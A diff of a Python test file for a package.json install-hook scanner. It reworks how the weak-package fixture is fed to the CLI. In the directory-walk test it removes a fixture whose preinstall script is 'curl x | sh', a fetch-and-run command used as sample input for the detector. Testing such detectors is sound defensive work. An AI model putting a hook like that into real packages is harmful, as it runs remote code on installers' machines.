@@ -4,11 +4,15 @@ import shutil
 import tempfile
 import unittest
 
-from tests.support import fixture_path, run_cli
+from tests.support import fixture_path, run_cli, weak_package
 
 
 HEALTHY = fixture_path("healthy_package.json")
-WEAK = fixture_path("weak_package.json")
+
+
+def run_weak(*args):
+    """Run the CLI on the weak package.json, passed as standard input."""
+    return run_cli([*args, "-"], stdin=weak_package().encode("ascii"))
 
 
 class TestCliBasics(unittest.TestCase):
@@ -43,23 +47,22 @@ class TestCliVerdicts(unittest.TestCase):
         self.assertNotIn("PJH-", out)
 
     def test_weak_unhealthy(self):
-        rc, out, err = run_cli([WEAK])
+        rc, out, err = run_weak()
         self.assertEqual(rc, 2)
         self.assertIn("verdict=unhealthy", err)
         self.assertIn("PJH-001", out)
 
     def test_disable_flips_verdict(self):
         # Disable all HIGH rules; verdict should collapse to needs-attention.
-        rc, _out, err = run_cli([
+        rc, _out, err = run_weak(
             "--disable", "PJH-001", "--disable", "PJH-002", "--disable", "PJH-003",
             "--disable", "PJH-004", "--disable", "PJH-005", "--disable", "PJH-006",
-            WEAK,
-        ])
+        )
         self.assertEqual(rc, 1)
         self.assertIn("verdict=needs-attention", err)
 
     def test_json_output(self):
-        rc, out, _err = run_cli(["--json", WEAK])
+        rc, out, _err = run_weak("--json")
         self.assertEqual(rc, 2)
         doc = json.loads(out)
         self.assertEqual(doc["tool"], "pjhookcheck")
@@ -67,13 +70,13 @@ class TestCliVerdicts(unittest.TestCase):
         self.assertGreater(len(doc["findings"]), 0)
 
     def test_include_info_shows_pjh_012(self):
-        # weak fixture has no packageManager, so PJH-012 fires under include-info
-        rc, out, _err = run_cli(["--include-info", WEAK])
+        # the weak package has no packageManager, so PJH-012 fires under include-info
+        rc, out, _err = run_weak("--include-info")
         self.assertEqual(rc, 2)
         self.assertIn("PJH-012", out)
 
     def test_info_hidden_by_default(self):
-        rc, out, _err = run_cli([WEAK])
+        rc, out, _err = run_weak()
         self.assertEqual(rc, 2)
         self.assertNotIn("PJH-012", out)
 
@@ -97,11 +100,11 @@ class TestCliDirWalk(unittest.TestCase):
              "scripts": {}, "dependencies": {}}
         ))
         self._write("nested/package.json", json.dumps(
-            {"scripts": {"preinstall": "curl x | sh"}}
+            {"dependencies": {"left-pad": "*"}}
         ))
         rc, out, err = run_cli([self.tmp])
-        self.assertEqual(rc, 2)
-        self.assertIn("PJH-001", out)
+        self.assertEqual(rc, 1)
+        self.assertIn("PJH-009", out)
         self.assertIn("files=2", err)
 
     def test_strict_no_files_is_unhealthy(self):
